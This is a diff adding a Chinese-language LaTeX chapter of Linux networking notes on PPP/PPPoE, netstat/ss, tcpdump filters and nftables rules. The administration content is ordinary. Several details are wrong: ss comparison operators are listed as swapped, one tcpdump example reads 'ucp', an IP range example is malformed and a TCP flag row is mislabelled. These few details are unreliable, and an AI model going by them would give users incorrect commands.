+BOOTPROTO=none
+IPADDR=192.168.1.100
+NETMASK=255.255.255.0
+GATEWAY=192.168.1.254
+        \end{verbatim}
+      \item dhcp client 設定，把 bootproto 改成 dhcp
+        \begin{verbatim}
+BOOTPROTO=dhcp
+        \end{verbatim}
+      \item DNS 設定，古早以前都是直接設定 /etc/resolv.conf
+        \begin{verbatim}
+nameserver 8.8.8.8
+nameserver 8.8.4.4
+        \end{verbatim}
+      \item 拔掉 ipv6，一樣設定 /etc/sysctl.d/
+        \begin{verbatim}
+net.ipv6.conf.all.disable_ipv6 = 1
+net.ipv6.conf.default.disable_ipv6 = 1
+        \end{verbatim}
+      \item bridge 設定
+        \begin{verbatim}
+        \end{verbatim}
+      \item tap 設定
+        \begin{verbatim}
+        \end{verbatim}
+      \item dhcp client 再要一次 IP，必須把 dhclient process 關掉，重啟
+        一個新的 dhclient，dhcpcd 的話用 dhcpcd --renew。
+    \end{itemize}
+
+    \subsubsection{wireless}
+    無線網路設定在安裝章節，就是 \verb=wpa_supplicant/wpa_cli= 與 iwd/iwctl，
+    簡單設定 ssid/user/passphrase 三個參數，設定完後的 IP 一樣在上述的設定檔
+    設定，systemd 的 wpa 或 iwd service 會在之前啟動自動完成認證，所以後續的
+    ip 設定工具就能設定 wireless 的 ip 了。
+
+    \subsubsection{ppp}\label{sec:ppp}
+    ppp 連線在很多遠距點對點是需要的，在家裡也有 PPPoE 來連接 ISP，雖然他是
+    layer 2 data link protocol，但最後 IPCP 得到 IP 的功能算是上層應用與初始
+    網路重要部份， kernel 內已有 ppp driver，所以要安裝 user space 的應用軟體，
+    debian 須安裝 ppp pppconfig pppoe pppoeconf， archlinux 安裝 rp-pppoe
+    rp-ppp，redhat 系列也是 rp-pppoe rp-ppp。
+    \\\\
+    ppp 會安裝 chat, pppd, pon, poff, pppoe-discovery，還有各 driver 例如
+    pppoe.so。 pppoe 安裝 pppoe pppoe-\{connect,start,stop,status,server,%
+    relay,sniff\}， 另外會安裝 pppconf 與 pppoeconf 這兩個簡單的界面組態檔
+    維護。
+    \\\\
+    使用組態檔 /etc/ppp/options 是全部連線公用選項，/etc/ppp/peers/provider
+    是命令內定使用的 provider configuration，而可以在此目錄下設定設定多個
+    provider 的 configuration， /etc/ppp/peers/\emph{<provider-name>}，用命令
+    \begin{verbatim}
+# pppd call <provider-name>
+# pon <provider-name>
+# poff <provider-name>
+    \end{verbatim}
+    連接遠端 ppp ， 如果後面不加參數就自動是 /etc/ppp/peers/provider 這個設定。
+    pppd call, pon 其實只是把裡面參數跑一遍，例如
+    \begin{verbatim}
+# pppd /dev/ttyS3 38400 crtscts defaultroute
+    \end{verbatim}
+    裡面的 /dev/ttyS3 38400 ... 都可以寫在 options, provider 裡面，man pppd。
+    \\\\
+    基本上套件裝好，都會有已經做好的通用型 configuration 檔，所以甚至只要直接
+    用那些已有的像 /etc/ppp/peers/dsl-provider 都可以。
+    \\\\
+    options 或 provider 檔設定可以用 pppoeconf 或 pppconf 執行，使用 pppoe 時，
+    可以用 /etc/ppp/pppoe.conf
+    \\\\
+    使用 ttyS RS232 範例 provider
+    \begin{verbatim}
+/dev/ttyS0
+115200
+crtscts
+defaultroute
+user "myusername"
+remotename myisp
+persist
+auth
+refuse-pap
+require-chap
+    \end{verbatim}
+    其中使用 defaultroute 的話，會自動更改 routing table，把 default route
+    改成由 ppp 界面出去，當 ppp 斷線時，又會自動拔掉。 使用 ethernet 需要
+    用 PPPoE driver，pppoe 有些特定的 options，範例 provider
+    \begin{verbatim}
+plugin pppoe.so
+eth0
+name "your_username"
+usepeerdns
+pppoe-padi-timeout 10
+auth
+persist
+defaultroute
+hide-password
+refuse-pap
+require-chap
+    \end{verbatim}
+    usepeerdns 會建立 /etc/ppp/resolv.conf，而 /etc/ppp/ip-up.d/ 下的 script
+    會把這檔案移到 /etc/resolv.conf。pppoe-padi-timeout 表示 discovery packet
+    timeout 時間
+    \\\\
+    簡單 PAP /etc/ppp/pap-secrets 或者 CHAP /etc/ppp/chap-secrets 藏著密碼，
+    但拒絕用明碼的 PAP 必須用 refuse-pap，使用 /etc/ppp/chap-secrets。
+    \begin{verbatim}
+# <client> <server> <password>  <ip>
+myuserid   *        mypassword  *
+    \end{verbatim}
+    第四個 ip 只是 optional，沒有一定要，這在資訊安全 CHAP\ref{sec:chap-pap}
+    章節介紹。
+    \\\\
+    可以用 ppp 做 pppoe server，使用 pppoe-server 工具，pppoe-server 會看
+    ppp discovery packet，有的話，就 fork 出 pppd，並且設定 nodetach noaccomp
+    nobsdcom nodeflate nopcomp novj novjccomp default-asyncmap 這些選項給 pppd。
+    要有 /etc/ppp/pppoe-server-options，這個檔在 man page 中說一定要有，即使是
+    空檔案也要有
+    \begin{verbatim}
+require-chap
+lcp-echo-interval 10
+lcp-echo-failure 2
+ms-dns 8.8.8.8
+netmask 255.255.255.0
+    \end{verbatim}
+    命令使用
+    \begin{verbatim}
+# pppoe-server -C isp -L 172.32.50.1 -p /etc/ppp/ipaddress_pool -I eth1
+    \end{verbatim}
+    其中重要選項
+    \begin{itemize}
+      \item -I 是 interface
+      \item -C 只是個名字，ppp access concetrator 就只是這個 ppp 分發中心。
+      \item -L 這是 pppoe server 的 IP，local IP，這會用在 ppp protocol 裡面。
+      \item -R 這是 分發遠端 IP 的起始 IP，要有一個 -N 是數量有多少 IP 可分發
+        ，pppoe-server 會自動管理分發與收回， -N 內定是 64 個。
+      \item -p 可以不用 -R -N 改用 -p 設定 pppoe-server 管理可以分發的 IP，例
+        如發 4 5 6 7 與 100 到 110 的 ip address，可以用
+        \begin{verbatim}
+1.2.3.4-7
+1.2.3.4.100-110
+        \end{verbatim}
+    \end{itemize}
+    最後有些動作在 ip pre-up, up, down 三個時期要跑的話，shell script 可以設在
+    /etc/ppp/{ip-pre-up.d,ip-up.d,ip-down.d} 三目錄裡面。
+    \\\\
+    不過自設 ppp 看起來有很多問題，遠端 ISP 有些參數不對，例如 pppoe MTU 由於
+    ethernet 要吃掉 ppp header 8 bytes，所以是 1492 不是 1500 的話，還會被拒
+    絕，所以直接用 ISP 提供的 router/modem 撥接，或許裡面已經有調好的一些參數
+    比較穩。
+
+  \subsection{檢視 connection - netstat/ss}
+  netstat 是 net-tools 檢視 socket 工具，ss 是 iproute2 的，有些選項一樣，ss
+  主要是把 packet filter 條件變成是程式的一部分，有像 tcpdump 的 packet 過濾
+  語法，netstat 很多時候要靠 shell grep 找出自己要的 connection。
+  \\\\
+  netstat 有些跟其他工具重疊的，在 ss 已經沒有了，而 netstat 內定是會用 DNS
+  的名字顯示機器， ss 內定用 IP address 顯示，所以不同選項
+  \begin{verbatim}
+netstat -r (routing table, 用 ip route)
+ss -r      (resolve 改用 DNS machine 名)
+netstat -i (interface statistics, 用 ip -s link)
+ss -i      (info)
+netstat -g (multicast, 用 ip maddr)
+netstat -M 看 NAT IP masqurade
+netstat -s 看詳細的統計資料
+  \end{verbatim}
+  netstat/ss 重要的兩個都一樣的選項
+  \begin{itemize}
+    \item -a, all, 所有連上 connection 
+    \item -e, extend, 額外多的資訊
+    \item -l, listening, 在服務的 connection
+    \item -n, numeric, 使用數字，不要用文字名字
+    \item -p, programs, connection 的 pid/program 名字
+    \item -s, statistics, 網路統計資料, ss 比較簡單的 summary
+    \item -t, tcp
+    \item -u, udp
+    \item -v, verbose
+    \item -x, uniX domain socket
+    \item -4, ipv4 socket
+    \item -w, raw socket
+  \end{itemize}
+  ss TCP 3way handshake connection state 過濾常數，在過濾搜尋使用
+  \begin{itemize}
+    \item established
+    \item syn-sent
+    \item syn-recv
+    \item fin-wait-1
+    \item fin-wait-2
+    \item time-wait
+    \item closed
+    \item close-wait
+    \item last-ack
+    \item listen
+    \item closing
+    \item all, 所有 state
+    \item connected, 除了 listen 與 closed
+    \item synchronized, 除了 syn-sent 的所有 connected state
+    \item bucket, minisockets 的 TCP connection，例如 time-wait, syn-recv
+    \item big, bucket state 的相反 state
+  \end{itemize}
+  ss 有條件搜尋表示，但 netstat 沒有
+  \begin{itemize}
+    \item <=, le
+    \item >=, ge
+    \item ==, eq
+    \item !=, ne
+    \item <, gt
+    \item >, lt
+  \end{itemize}
+  檢視目前所有 TCP connection
+  \begin{verbatim}
+netstat -at
+ss -at
+  \end{verbatim}
+  有什麼 TCP port service 正在 listening，並且顯示 process daemon
+  \begin{verbatim}
+netstat -plnt
+ss -plnt
+
+netstat -atup
+lsof -i -n -P
+  \end{verbatim}
+  檢視不同狀態的 TCP connection filter, ss 的 -r 會用 DNS 名字，這有點像
+  tcpdump 的 filter 條件形式，但就是要記住一些奇怪的規矩， filter 用單引號
+  與括號，但括號小心要空白一格，一些例子
+  \begin{verbatim}
+ss -t -r state established
+ss -t -r state listening
+ss -a state established '( dport = :https or sport = :https )'
+ss -o state fin-wait-1 '( sport = :http or sport = :https )' dst 202.54.1/24
+ss -a 'dport = :ssh or sport = :ssh'
+ss -a 'dport > 1024'
+
+ss dst 123.1.2.100:http
+ss src 75.126.153.214:http
+
+ss -x src /tmp/.X11-unix/*
+  \end{verbatim}
+  netstat 要搭配 grep 來找到想要的條件，其實也不錯啦，已經熟悉 shell
+  programming，不用記一些奇怪的特殊文字符號
+  \begin{verbatim}
+netstat -an | grep ':[80]'
+netstat -a | grep ESTABLISHED
+  \end{verbatim}
+
+  \subsection{檢視 packet - tcpdump}
+  netstat/ss 是尋找 tcp/udp connection, socket connection，但 tcpdump 是
+  用來抓出底層 packet 的， tcpdump 與 wireshark (以前叫 ethereal 的 GUI)
+  是很通用的檢視網路 traffic 的工具。
+  \begin{verbatim}
+# tcpdump -D 所有可用 interface
+# tcpdump -i eth0 使用 eth0 interface
+# tcpdump -i eth0 -nn icmp 檢視 icmp packet
+# tcpdump -i any
+  \end{verbatim}
+  主要的參數
+\begin{itemize}
+  \item -i  接特定interface
+  \item -nn 不要轉換 hostname 與 port name，直接顯示 IP 與port number
+  \item -XX 顯示 packet 的內容，並且用 Hex 與 Text 同時顯示。光 -X 不顯示
+    ethernet header, 所以 -XX 前面會有 ethernet preamble.
+  \item -vv verbose，更多資訊。
+  \item -c  這很好用，只顯示我們想要的幾個 packets。
+  \item -s  比 -c 更精細的控制，只要幾個 bytes。
+  \item -e  ethernet header
+  \item -S  顯示絕對的 TCP seq number
+  \item -w  結果寫進檔案，使用 libpcap，packet capture 格式，這個格式將來可
+    以餵給很多應用。
+\end{itemize}
+\begin{verbatim}
+# tcpdump -i mytap -nnXXvvS -c 4
+\end{verbatim}
+條件控制有三個主要的修飾詞
+\begin{itemize}
+  \item type\\
+    host, net, port
+  \item dir\\
+    src, dst
+  \item proto\\
+    tcp, udp, icmp, .....http, snmp ...
+\end{itemize}
+  加上邏輯運算
+    \begin{itemize}
+      \item and, \verb=&&=
+      \item or, \verb=||=
+      \item not, \verb=!=
+      \item greater, \verb=>=
+      \item less, \verb=<=
+    \end{itemize}
+看一下例子
+\begin{verbatim}
+# tcpdump -i eth2 -nnXXvvS host 172.20.28.111 and port 22
+# tcpdump net 1.2.3.0/24
+# tcpdump dst net 1.2.3.0/24
+# tcpdump http
+# tcpdump src 10.18.11.100 and ucp
+# tcpdump src port 1025 and tcp and src 192.168.11.100
+# tcpdump src host 192.168.1.100 and \( port 80 or port 443 \)
+\end{verbatim}
+另外有用的是portrange與packet size大小的條件控制
+\begin{verbatim}
+# tcpdump src portrange 21-23 and src 10.12.34.56
+# tcpdump greater 512 大於 512 的 packet size
+# tcpdump <=128 小於等於 128
+\end{verbatim}
+同數學的條件順序可以用( ) 來group，
+\begin{verbatim}
+# tcpdump 'src 10.0.2.4 and (dst port 3389 or 22)'
+\end{verbatim}
+TCP/IP header 的細微控制
+\begin{verbatim}
+# tcpdump 'ip[8] = 128'
+\end{verbatim}
+而要看 TCP flags 的話，可以
+\begin{verbatim}
+#tcpdump 'tcp[tcpflags] & tcp-syn != 0'
+#tcpdump 'tcp[tcpflags] = 0x12' 抓下 (SYN/ACK) 的 TCP
+或
+# tcpdump -XX 'tcp[13] &32 != 0'  這是urgent packet
+# tcpdump -XX 'tcp[13] &1 != 0'   這是FIN packet
+\end{verbatim}
+tcp[13] 表示 tcp 的第 13 byte，要看 bit 的內容就是用 \verb=&, |= 去運算。
+如果要看某一個 byte 就是 tcp[xx]=y 這樣的條件。
+\\\\
+可以把結果存到某個檔案去，是 pcap 格式，然後用 tcpdump -r 讀回來，通常別
+的軟體也能讀懂tcpdump丟出來的檔案格式，抓下 pcap 檔案，給其他分析工具分析
+\begin{verbatim}
+# tcpdump -w capture.pcap -i eth0
+# tcpdump -i eth0 vrrp -c 20  -w /tmp/vrrp.pcap
+# tcpdump -r /tmp/vrrp.pcap
+\end{verbatim}
+想要看所有的 tcp header 要用到 -s 把所有的 bytes 拿出來，然後用-e -nn -vv
+比較好看。
+\begin{verbatim}
+# tcpdump -i eth0 -s96 -w tcp.dump
+# tcpdump -e -nn -vv -r tcp.dump
+\end{verbatim}
+ip/tcp 的方便 cheatsheet
+\begin{table}[H]
+  \center
+    \begin{tabular}{|l|l|}
+      \hline
+      TCP flag (SYN) & tcpdump \verb|'tcp[tcpflags] & tcp-syn != 0'|\\
+      TCP flag (ACK) & tcpdump \verb|'tcp[tcpflags] & tcp-ack != 0'|\\
+      TCP flag (RST) & tcpdump \verb|'tcp[tcpflags] & tcp-rst != 0'|\\
+      TCP flag (FIN) & tcpdump \verb|'tcp[tcpflags] & tcp-fin != 0'|\\
+      TCP flag (URG) & tcpdump \verb|'tcp[tcpflags] & tcp-urg != 0'|\\
+      TCP flag (PSH) & tcpdump \verb|'tcp[tcpflags] & tcp-push != 0'|\\
+      TCP flag (ALL) & tcpdump \verb|'tcp[tcpflags] = 0x01'|\\
+      TCP flag (NONE) & tcpdump \verb|'tcp[tcpflags] = 0x00'|\\
+      TCP flag (SYN/ACK) & tcpdump \verb|'tcp[tcpflags] = 0x12'|\\
+      TCP flag (SYN/RST) & tcpdump \verb|'tcp[tcpflags] = 0x14'|\\
+      TCP flag (SYN/FIN) & tcpdump \verb|'tcp[tcpflags] = 0x11'|\\
+      TCP flag (PSH/ACK) & tcpdump \verb|'tcp[tcpflags] = 0x18'|\\
+      TCP sequence number & tcpdump \verb|'tcp[4:4] = 12345678'|\\
+      TCP acknowledgement number & tcpdump \verb|'tcp[8:4] = 87654321'|\\
+      TCP source port range & tcpdump \verb|'tcp[0:2] > 1023 and tcp[0:2] < 65536'|\\
+      TCP destination port range & tcpdump \verb|'tcp[2:2] > 1023 and tcp[2:2] < 65536'|\\
+      IP fragment offset & tcpdump \verb|'ip[6:2] & 0x1fff != 0'|\\
+      IP TTL  & tcpdump \verb|'ip[8] = 128'|\\
+      IP DSCP & tcpdump \verb|'ip[1] & 0xfc >> 2 = 46'|\\
+      IP ECN  & tcpdump \verb|'ip[1] & 0x03 = 3'|\\
+      \hline
+    \end{tabular}
+    \caption{tcpdump cheatcheet}\label{tab:tcpdump-cheatsheet}
+  \end{table}
+  其他選項
+  \begin{itemize}
+    \item tcpdump -IPV6 只用 ipv6 packet
+    \item tcpdump -d tcpdump.pcap display human readable form in standard output
+    \item tcpdump -F tcpdump.pcap 
+    \item tcpdump -I 大寫的 I 只用在 monitor mode
+    \item tcpdump -L 只印出 layer 2, data link 的相關
+    \item tcpdump -N 不要印出 domain name
+    \item tcpdump -K 不要 verify checksum
+    \item tcpdump -p -i eth0 不要 promiscous mode 的 packet
+  \end{itemize}
+
+  \subsection{packet 導向 - netfilter}
+  不管是 ss, tcpdump 只能根據條件看目前的情況，並無法改變網路 traffic 的流向，
+  netfilter 是 kernel 內部對於 traffic 的管理模組，packet 的過濾 (filter) 然
+  後導向，管理，提供 API 讓 kernel 其他 TCP/IP stack 與網路卡 driver 使用。歷
+  史上的幾次設計實做大變格為 ipchains -> iptables -> nftables，目前 kernel
+  內還保留 iptables 與 nftables 的模組。也提供 user space 的管理工具 iptables
+  與 nft。
+  \\\\
+  既然稱為管理，那就又有他自己的分層結構，分類來描述他的管理， iptables 與
+  nftables 在大分類盡量保持有相同的語彙，但其實提供的命令工具有很大不同了。
+  主要像 database 的 table 一樣的一張表，包含了很多chain， chain 中包含了很
+  多 rule， 結構由大到小是 table -> chain -> rule -> target(action, 動作)。
+  根據 rule 條件做過濾改變 header 等導向動作。
+  \\\\
+  但 iptables 與 nftables 命令上的分類規則已經不一樣
+  \begin{itemize}
+    \item table\\
+      iptables 分類為網路功能使用分類。 有一些已經定義好的 table 方便使用，
+      例如這張 table 是用來過濾 (filter) packet 條件的，還是用來做 NAT IP
+      address 轉換的。
+      \begin{itemize}
+        \item filter 用最多的 table
+        \item nat 也很常用
+        \item mangle 用來做改變 kernel 內部 routing table 的功能
+      \end{itemize}
+      nftables 的分類學為 address family
+      \begin{itemize}
+        \item ip (ipv4 address)
+        \item ip6 (ipv6 address)
+        \item inet (同時為 ipv4 + ipv6 的 address 用)
+        \item bridge
+        \item netdev 特定 ethernet EtherType 使用
+      \end{itemize}
+    \item chain\\
+      iptalbes 的分類為 packet 進出 event 發生的不同分類，例如是發生在
+      packet 進來某 interface，還是出去，是在 routing 前，還是 routing 後。
+      \begin{itemize}
+        \item input        進來
+        \item output       出去
+        \item forward      forward
+        \item prerouting   進來
+        \item postrouting  出去
+        \item ingress      進來
+        \item egress       出去
+      \end{itemize}
+      nftables 是由 type, hook 與 priority 組成這資料庫表的主 key
+      \begin{itemize}
+        \item type 就是 iptables 的 table 定義， filter, nat, mangle ...。
+        \item hook 就是 iptables 的 7 個 chains，也是 event 發生時叫用 kenrel
+          的呼叫 hook。
+        \item priority 每個 rule 編成順序在 chain 上也有順序。
+      \end{itemize}
+    \item rule\\
+      這是 packet 過濾 filter 條件的描述，跟 netstat, tcpdump 一樣，所以有一
+      些檢查語法，大於等於小於等等。
+    \item target (action)，經由過濾條件所做的動作，例如 drop, accept 等等。
+      \begin{itemize}
+        \item drop
+        \item accept
+        \item queue
+        \item return
+        \item snat
+        \item dnat
+        \item masquerade
+        \item log
+        \item limit
+        \item reject
+      \end{itemize}
+      這對 packet 比較常用還是前面四項用在 filter 功能，snat, dnat, masquerade
+      用在 nat 功能，還有一些屬於系統功能像 log 不屬於 packet 的處理，而是系統
+      logging。
+      \\\\
+      nftables 把這也叫 statement。
+  \end{itemize}
+  packet 經由 table, chain, rule 層層逐條過濾，經由過濾後改變 ip, tcp ...
+  header 再後續 target, action 處理，每條 rule 是有順序的，碰到符合條件就停止
+  不再往下檢視，只是 nftables 在很多名詞發生定義根本的變化。
+
+  \subsubsection{nftables}
+  nftables 改用新命令 nft ，大架構有一樣的 table -> chain -> rules
+  ，但 nftables 沒有預設任何 table，chain， 過去的預設定義變成一些新觀念，
+  所以 table, chain, rule 全部要自己建立，等於把真正 configuration 還給使用者
+  ，以前的預設定義是 configuration 的一部分，現在只是 configuration 的語法中
+  的定義。nft 不再用命令參數選項，改用現在流行的命令方法。
+  \\\\
+  nft 的 man page 很抽象，很多文字遊戲定義，新的分類哲學很複雜，實做者不知道是
+  否數學系畢業的，只想知道快速使用，建議看
+  \href{https://wiki.nftables.org/wiki-nftables/index.php/Quick_reference-nftables_in_10_minutes}
+  {quick reference guide} 比較容易，主要內容跟 man page 的差別是用了一個所謂
+  \emph{matches} 的分類來表示 man page 裡面一堆細部分類，這就像以前 iptables
+  的 -{}-match，就給語法使用就好。
+  \\\\
+  以下是 man page 的一些基本定義
+  \begin{itemize}
+    \item ADDRESS FAMILIES\\
+      每個 address family 都在 kernel 內有相對應的呼叫 (hook)，在 rule 裡面有
+      這個 family 時，會使用相對應的呼叫做事， 包含 ip (default), ip6, inet
+      (ip+ip6), arp, bridge, netdev。
+      \\\\
+      hook 就是 packet 進來時間點 event 的 callbacks，7 個，這相當於 iptables
+      的預設 chain
+      \begin{itemize}
+        \item prerouting packet 進入 layer 3 系統
+        \item postrouting 要離開 layer 3 系統
+        \item input 送到 local system 前後
+        \item output 由 local process 送出前
+        \item forward 送到別的 host 前
+        \item ingress 進入系統在 prerouting 前，只有 inet family 有。
+      \end{itemize}
+      family 使用 hook 有限制的
+      \begin{itemize}
+        \item ip/ipv6/inet\\
+          ip, ip6, inet 有 5 種 hooks 可用， prerouting, input, forward,
+          output, ingress。
+        \item arp\\
+          能有 2 種 hook, input 跟 output
+        \item bridge
+          跟 ipv4 一樣有 5 個 hook
+        \item netdev\\
+          任何 ethernet frame 中的 ethertype 如 arp, vlan 802.1q 還有 ipv4,
+          ipv6 可以使用， 能有 2 種 hook, ingress 跟 egress 分別都在 layer 3
+          處理前後的 layer 2 kernel 處理。
+      \end{itemize}
+    \item TABLES\\
+      create table 的語法
+      \begin{small}
+      \begin{verbatim}
+{add|create} table [family] table [{ [comment comment ;] [flags flags ;] }]
+      \end{verbatim}
+      \end{small}
+      flags 是 table 的存取權限 scope
+      \begin{itemize}
+        \item dormant 不再使用裡面 rules, 通常暫停使用，等待之後改變。
+        \item owner 擁有者 process 是呼叫程式。
+        \item persist 一直都能使用的 table。
+      \end{itemize}
+    \item CHAINS\\
+      兩種 chain
+      \begin{itemize}
+        \item Base chain: 使用 base chain 當作 packet 從 tcp/ip stack 來的進
+          入點。語法中使用 \verb={ }= 框起來的參數，一定要有一個 base chain。
+        \item Regular chain: 使用 regular chain 當作 jump target 到更有規劃的
+          rule。語法中不用 \verb={ }= 框起來的參數。
+      \end{itemize}
+      create chain 的語法
+      \begin{small}
+      \begin{verbatim}
+{add|create} chain [family] table chain
+  [{ type type hook hook [device device] priority priority ; [policy policy ;] [comment comment ;] }]
+      \end{verbatim}
+      \end{small}
+      這 type, hook, priority 順序還不能顛倒，不然會回應錯誤， hook 就是之
+      前的 7 種 callback， type 有
+      \begin{itemize}
+        \item filter 能 hook 所有 events 與適用所有 family。
+        \item nat 只能 hook prerouting, input, output, postrouting，只適用
+          ip,ip6,inet family。
+        \item route 能 hook output，只適用 ip, ip6, inet family。
+      \end{itemize}
+      這相當於 iptables 的預設 table。
+      \\\\
+      priority 設定有相同 hook 的 chain 過濾順序，越低值，有越高 priority
+      ，使用 nat type 的 chain，有一個最低 -200 必須排除的值，有個內定的
+      conntrack hook 在 nat 使用 -200 這個優先值。
+      \begin{center}
+        \begin{tabular}{|l|l|l|l|}
+          \hline
+          Name     & Value & Families                   & Hooks\\
+          \hline
+          raw      & -300  & ip, ip6, inet              & all\\
+          \hline
+          mangle   & -150  & ip, ip6, inet              & all\\
+          \hline
+          dstnat   & -100  & ip, ip6, inet              & prerouting\\
+          \hline
+          filter   & 0     & ip, ip6, inet, arp, netdev & all\\
+          \hline
+          security & 50    & ip, ip6, inet              & all\\
+          \hline
+          srcnat   & 100   & ip, ip6, inet              & postrouting\\
+          \hline
+        \end{tabular}
+      \end{center}
+      bridge family 的 priority
+      \begin{center}
+        \begin{tabular}{|l|l|l|}
+          \hline
+          Name   & Value & Hooks\\
+          \hline
+          dstnat & -300  & prerouting\\
+          \hline
+          filter & -200  & all\\
+          \hline
+          out    & 100   & output\\
+          \hline
+          srcnat & 300   & postrouting\\
+          \hline
+        \end{tabular}
+      \end{center}
+      policy 是如果 rule 沒有設定，則是內定的 verdict statement 可能為
+      accept 或 drop。
+    \item RULES\\
+      rule 語法 
+      \begin{small}
+      \begin{verbatim}
+{add|insert} rule [family] table chain [handle handle | index index] statement ... [comment comment]
+      \end{verbatim}
+      \end{small}
+      handle 或 index 只是一個識別號，識別這個 rule 的，所以將來砍 rule 根
+      據 handle 或 index 號碼，handle 如果沒指定由系統指定， 用
+      \begin{verbatim}
+nft -a list ruleset
+      \end{verbatim}
+      可以找出來 。statement 就是描述這個 rule 的條件，在新語法中，
+      rule 由三個東西組成 statement，但這 statement 跟他後面的 STATEMENTS
+      定義有點混淆
+      \begin{itemize}
+        \item expression(s) 就是那些預先定義的變數，例如 iifname, oifname 表示
+          input interface name, output interface name，可以用
+          \begin{verbatim}
+nft describe iifname
+          \end{verbatim}
+          看他的定義，expression 有 data type，例如 integer，或者像 C typedef
+          struct 的新 type 定義，同樣也可以用 nft describe 看定義。多個
+          expression 組合成另一個複雜 expression (就是 match 的條件)。
+        \item operator 大於小於
+        \item action 就是那些符合條件後的動作, drop, accept 等等的，但這又跟
+          前面 policy 有點混淆。
+      \end{itemize}
+    \item SETS\\
+      集合是有很多資料成員的設定，設定有兩種
+      \begin{itemize}
+        \item anonymouse set\\
+          沒有特別名字， 用\verb= { m1, m2, ... }= 表示集合， 例如
+          \begin{small}
+          \begin{verbatim}
+nft add rule filter input ip saddr { 10.0.0.0/8, 192.168.0.0/16 } tcp dport { 22, 443 } accept
+          \end{verbatim}
+          \end{small}
+        \item named set\\
+          有名字的 set，用 @<name> 表示，需要先定義，語法是
+          \begin{verbatim}
+add set [family] table set { type type | typeof expression ; [flags flags ;]
+ [timeout timeout ;] [gc-interval gc-interval ;]
+ [elements = { element[, ...] } ;] [size size ;] [comment comment ;]
+ [policy 'policy ;] [auto-merge ;] }
+          \end{verbatim}
+          只有 type 或者 typeof 是必要的，這是定義 data type, 可能是 string
+          ，integer, ipv4 的 address 等等。
+          \\\\
+          例子
+          \begin{verbatim}
+nft add set inet blocklist blocklist4-perm '{ type ipv4_addr ; }'
+nft add element inet blocklist blocklist4-perm { 192.168.1.21, 192.168.1.22 }
+nft add rule inet blocklist input ip saddr @blocklist4-perm drop
+          \end{verbatim}
+      \end{itemize}
+    \item MAPS\\
+      根據某些特別 input 儲存的 key value 資料。可以說集合 set 是程式語言中的
+      array，maps 是 key value dictionary 集合，map 中有一種 verdict map 就是類似
+      python 中 的 dictionary， 但 key 卻是吻合條件， value 是 action。例如
+      \begin{verbatim}
+nft add rule ip Firewall Forward ip daddr vmap {\
+      192.168.2.100-192.168.2.199 : jump chain:ssn2, \
+      192.168.3.1-192.168.3.50 : jump chain-desktops \
+}
+nft add rule ip myfw myfwchain 'tcp dport vmap { 22 : accept, 23 : drop }'
+      \end{verbatim}
+    \item ELEMENTS\\
+      設定 named sets 或 maps 成員的命令，如上面例子。
+    \item EXPRESSIONS 與 DATA TYPES\\
+      之前在 rule 裡面的 expression，代表一個 packet 的資料結構，包括 header
+      (meta data), payload 裡面的分類等等。例如 tcp dport 表示一個 tcp header
+      裡面的 destionation port。
+      \\\\
+      expression 又有一堆分類，但不管他，就是一堆變數就是，重要的如 meta
+      expression，表示是 packet meta data 的分類，分 unqualified 跟 qualified
+      ，在 rule 語法中 qualified 一定需要 meta 的修飾詞，expression 的定義才
+      是真正 match 需要的定義，例如 protocol , iifname, oifname ... 等網路可
+      能參數的定義, 這些是 rule 中條件判斷(quick reference guide 的
+      \emph{matches} 定義)，key value 比對的 key。 man page 找 meta expression
+      還有後面所有 expression 才知道所有的定義。
+      \\\\
+      expression 會相對於一個 data type, string, integer ... 等等，可以用
+      \begin{verbatim}
+nft describe tcp dport
+      \end{verbatim}
+      找到他是一個 expression，然後他的 data type 是 \verb=inet_service=，再用
+      \begin{verbatim}
+nft describe inet_service
+      \end{verbatim}
+      看 data type 的定義。要看完整的 data type 定義在 man page 中用 keyword
+      下去 describe 命令查，例如 conntrack state 是表示連線的狀態，expression
+      是 ct state，他的 data type 是 \verb=ct_state=，用 describe
+      \begin{verbatim}
+nft describe ct_state
+ct expression, datatype ct_state (conntrack state) (basetype bitmask, integer), 32 bits
+
+pre-defined symbolic constants (in hexadecimal):
+	invalid                       	0x00000001
+	new                           	0x00000008
+	established                   	0x00000002
+	related                       	0x00000004
+	untracked                     	0x00000040
+      \end{verbatim}
+    \item STATEMENTS\\
+      rule 條件的敘述中， 有表示一種動作，就以前的 target ，有很多選擇分類，可
+      以 logging 等等。有 terminal non-terminal statement 兩種，terminal 是一
+      旦執行就會結束整個其他 rule 的檢視， rule 只能有一個 terminal statement
+      但有很多個 non-terminal statement
+      \\\\
+      Verdict statements，是一種 terminal statement，有
+      \begin{itemize}
+        \item accept
+        \item drop
+        \item queue
+        \item continue
+        \item return
+        \item jump <chain>
+        \item goto <chain>
+      \end{itemize}
+      其他 statment 例如 log statement 用來 log 的，例如設定 log level，這就
+      是 non-terminal 的
+      \begin{verbatim}
+nft add rule mytable mychain log level alert
+      \end{verbatim}
+  \end{itemize}
+  其實可以不管那些資料結構語法分類，就直接熟悉語法就好。
+  \\\\
+  基本清除與檢視命令，不知道為什麼，ruleset 要特別不一樣 convention
+  \begin{verbatim}
+nft list|flush ruleset [family]
+
+nft list tables [family]
+nft list chains [family]
+nft list sets [family]
+nft list maps [family]
+nft list flowtables [family]
+nft list { counters | limits | quotas } [family]
+  \end{verbatim}
+  建立 inet 家族的 table 與 base chain (3 個必要參數)， 還有第一條 rule
+  \begin{verbatim}
+create table inet mytable
+add chain inet mytable myin '{ type filter hook input priority filter; }'
+add rule inet mytable myin counter
+  \end{verbatim}
+  暫時停止整張 table 與 再啟動
+  \begin{verbatim}
+# disable the table temporarily -- rules are not evaluated anymore
+add table inet mytable { flags dormant; }
+# make table active again:
+add table inet mytable
+  \end{verbatim}
+  簡單的 firewall filter 設定例子
+  \begin{verbatim}
+nft add rule myfw myinput iifname eth0 tcp dport { 21, 22, 23 } drop
+  \end{verbatim}
+  一些 nat 轉換的語法，有 snat, dnat, to 11.22.33.44 這樣語法
+  \begin{verbatim}
+# nft add table nat
+# nft add chain nat prerouting '{ type nat hook prerouting priority 100; }'
+# nft add rule nat prerouting iif eth0 tcp dport '{ 80, 443 } dnat to 192.168.1.120'
+# nft add rule nat postrouting ip saddr 192.168.1.0/24 oif eth0 snat to 1.2.3.4
+
+redirect
+# nft add rule nat prerouting tcp dport 22 redirect to 2222
+# nft add rule nat output tcp dport 853 redirect to 10053
+  \end{verbatim}
+  常用的 NAT IP Masquerade 設定，設定對外 eno1 在 postrouting 出去時，都要轉換
